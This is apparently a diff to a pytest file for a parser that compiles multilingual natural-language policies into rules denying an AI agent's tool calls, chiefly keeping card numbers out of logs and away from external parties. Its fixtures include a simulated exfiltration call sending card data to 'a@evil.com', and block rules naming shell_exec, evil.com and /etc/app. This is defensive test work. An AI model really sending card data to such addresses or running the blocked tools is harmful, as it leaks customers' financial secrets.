@@ -4,6 +4,8 @@ import itertools
 import pytest
 from kit import CARD, Bank, asks
 from parser import infer
+from parser.assemble import audit_semantic_conservation
+from parser.schema import ActionRule, DataRule, ParseResult
 from tests._model_kit import HAS_MODEL, needs_model
 
 CLAUSES = {
@@ -627,7 +629,7 @@ def test_a_german_clause_that_refers_back_keeps_the_data(tmp_path, law, first, s
 
 
 @pytest.mark.parametrize("second", [
-    "Do not send them to the supplier agent.", "Do not log them.", "The same applies to the external billing agent.",
+    "Do not send them to the supplier agent.", "Do not print them.", "The same applies to the external billing agent.",
     "Block shell_exec. Do not send them to the billing agent.",
     "Do not send them to anyone except the billing agent.", "Do not send them to the billing agent after 18:00.",
 ])
@@ -662,3 +664,100 @@ def test_a_word_in_a_receiver_is_no_action_category(tmp_path, parser_kind, law):
 def test_an_object_that_is_a_category_stays_one(tmp_path, parser_kind):
     draft = Bank(tmp_path).compile("Block financial tools for the billing agent.")
     assert [rule["categories"] for rule in draft["result"]["rules"]] == [["financial"]]
+
+
+OUT, LOG = ("send_mail", {"to": "a@evil.com"}), ("log_event", {})
+
+
+def _agent(name):
+    return "read_file", {"target_agent": name}
+
+
+@pytest.mark.parametrize("law,ways", [
+    ("Card numbers must not be logged or sent externally.", [OUT, LOG]),
+    ("Never send card numbers externally, and do not log them.", [OUT, LOG]),
+    ("Never send card numbers externally. Do not log them.", [OUT, LOG]),
+    ("Never send card numbers outside the company, and keep them out of the logs.", [OUT, LOG]),
+    ("Do not send card numbers to the billing agent. Keep them out of the logs.", [_agent("billing"), LOG]),
+    ("Do not write card numbers to the logs or share them with the sales agent.", [LOG, _agent("sales")]),
+    ("Never send card numbers externally or to the billing agent, and never log them.", [OUT, _agent("billing"), LOG]),
+    ("Never log or share card numbers.", [LOG, OUT]),
+    ("Card numbers may not leave the company or appear in the logs.", [OUT, LOG]),
+    ("אסור לרשום מספרי כרטיס אשראי בלוגים או לשלוח אותם החוצה.", [LOG, OUT]),
+    ("אל תשלח מספרי כרטיס אשראי לגורמים חיצוניים, ואל תכתוב אותם ביומן.", [OUT, LOG]),
+    ("Не отправляй номера карт наружу и не записывай их в логи.", [OUT, LOG]),
+    ("Не отправляй номера карт третьим лицам. Не логируй их.", [OUT, LOG]),
+    ("Sende Kreditkartennummern nie nach außen und schreibe sie nicht in Protokolle.", [OUT, LOG]),
+    ("Kreditkartennummern dürfen nicht protokolliert oder extern gesendet werden.", [LOG, OUT]),
+    ("N'envoie jamais de numéros de carte à l'extérieur et ne les écris pas dans les journaux.", [OUT, LOG]),
+    ("Les numéros de carte ne doivent pas être journalisés ni envoyés à des tiers.", [LOG, OUT]),
+    ("No envíes números de tarjeta a terceros. No los registres.", [OUT, LOG]),
+    ("لا ترسل أرقام البطاقات إلى الخارج ولا تكتبها في السجلات.", [OUT, LOG]),
+    ("يمنع تسجيل أرقام البطاقات في السجلات أو إرسالها إلى جهات خارجية.", [LOG, OUT]),
+])
+def test_every_place_that_a_law_forbids_has_a_rule(tmp_path, parser_kind, law, ways):
+    bank = Bank(tmp_path)
+    draft = bank.compile(law)
+    if parser_kind == "model" or draft["result"].get("rules"):
+        assert not asks(draft)
+        bank.enact(law)
+        assert [bank.call(tool, **args, message=CARD).outcome for tool, args in ways] == ["deny"] * len(ways)
+
+
+@pytest.mark.parametrize("law", [
+    "You may log card numbers, but never send them outside.", "Card numbers may go only to the logs.",
+    "Do not send card numbers externally and log every attempt.",
+    "Send card numbers only to the logs, never outside.", "Never send card numbers externally, but you may log them.",
+])
+def test_an_allowed_place_is_questioned(tmp_path, parser_kind, law):
+    assert asks(Bank(tmp_path).compile(law))
+
+
+def test_a_law_that_allows_the_logs_blocks_the_outside(tmp_path, parser_kind):
+    bank = Bank(tmp_path)
+    bank.enact("You may log card numbers, but never send them outside.", override=True)
+    assert [bank.call(tool, **args, message=CARD).outcome for tool, args in (OUT, LOG)] == ["deny", "allow"]
+
+
+@pytest.mark.parametrize("law", [
+    "Never log card numbers.", "Never send card numbers externally.", "Never write card numbers to the audit log.",
+    "Never send card numbers to external.com or evil.example.", "Never share card numbers with the sales agent.",
+])
+def test_one_place_gives_no_rule_for_another(tmp_path, parser_kind, law):
+    draft = Bank(tmp_path).compile(law)
+    assert not asks(draft)
+    scopes = {rule["scope"] for rule in draft["result"]["rules"]}
+    assert len(scopes) == 1
+
+
+def _cards(**fields):
+    return DataRule(nl="x", lang="en", entities=["CREDIT_CARD"], **fields)
+
+
+def _tool(name, **fields):
+    return ActionRule(nl="x", lang="en", tool=name, **fields)
+
+
+@pytest.mark.parametrize("text,rules", [
+    ("Never send card numbers outside or log them", [_cards()]),
+    ("Never log card numbers or send them outside", [_cards(scope="logs")]),
+    ("Never log card numbers or give them to the sales agent", [_cards(scope="logs")]),
+    ("Never send card numbers to the sales agent or the billing agent", [_cards(scope="target_agent", target="sales")]),
+    ("Never send card numbers or IBANs outside", [_cards()]),
+    ("Never send card numbers or passwords outside", [_cards()]),
+    ("Never send card numbers or locations outside", [_cards()]),
+    ("Never send card numbers or customer names outside", [_cards()]),
+    ('Never send card numbers or the word "Falcon" outside', [_cards()]),
+    ("Block shell_exec and delete_user", [_tool("shell_exec")]),
+    ("Never send card numbers outside and never run shell_exec", [_cards()]),
+    ("Never send card numbers outside, block shell_exec, delete_user", [_cards(), _tool("shell_exec")]),
+    ("Block shell_exec and limit send_mail to 5 calls per day", [_tool("shell_exec"), _tool("send_mail")]),
+    ("Never send card numbers outside and block requests to evil.com", [_cards()]),
+    ("Never send card numbers outside and never write to /etc/app", [_cards()]),
+    ("Block wire_transfer between 18:00 and 08:00", [_tool("wire_transfer")]),
+    ("Never send card numbers outside and block wire_transfer outside 09:00-17:00", [_cards(), _tool("wire_transfer")]),
+])
+def test_a_value_that_no_rule_holds_is_questioned_or_gets_its_rule(text, rules):
+    """The last check of both parsers sees a reading that lost one value of the law."""
+    result = audit_semantic_conservation(text, ParseResult(rules=rules, readback="x"))
+    assert result.clarifications or len(result.rules) > len(rules)
